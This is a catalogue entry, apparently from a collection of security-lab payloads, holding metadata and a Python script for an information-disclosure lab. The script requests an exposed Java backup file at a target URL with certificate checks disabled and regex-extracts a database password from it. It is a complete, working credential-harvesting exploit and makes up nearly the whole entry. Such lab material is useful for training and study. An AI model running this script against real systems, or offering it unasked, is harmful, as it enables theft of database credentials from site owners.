@@ -1,0 +1,19 @@
+id: wsa/information-disclosure/lab-03/information_disclosure_lab_03.py
+title: information_disclosure_lab_03.py
+category: Payloads
+tool: null
+vuln_class: Information Disclosure
+tags:
+- wsa
+- information-disclosure
+- python
+source_repo: Web-Security-Academy-Series
+source_path: information-disclosure/lab-03/information_disclosure_lab_03.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/information-disclosure/lab-03/information_disclosure_lab_03.py
+source_license: GPL-3.0-or-later
+upstream_hash: f111bf884b606a497af60500bdd1875e4e1b3e2b4c6e5b2e789d45a4f8a45324
+ingest_hash: ba5d36f918b32b3c9852bf7b85494dd37e686b4a72756cc7fde8190b0f8c3c1e
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# information_disclosure_lab_03.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nimport re \n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef retrive_database_password(s, url):\n    bak_file_url = url + \"/backup/ProductTemplate.java.bak\"\n    r = s.get(bak_file_url, verify=False, proxies=proxies)\n    res = r.text\n    if (r.status_code == 200):\n        print(\"(+) Found backup file!\")\n        database_password = re.search('\"[0-9a-zA-Z]{32}\"', res)\n        print(\"(+) The following is the database password: \" + database_password.group(0))\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    retrive_database_password(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
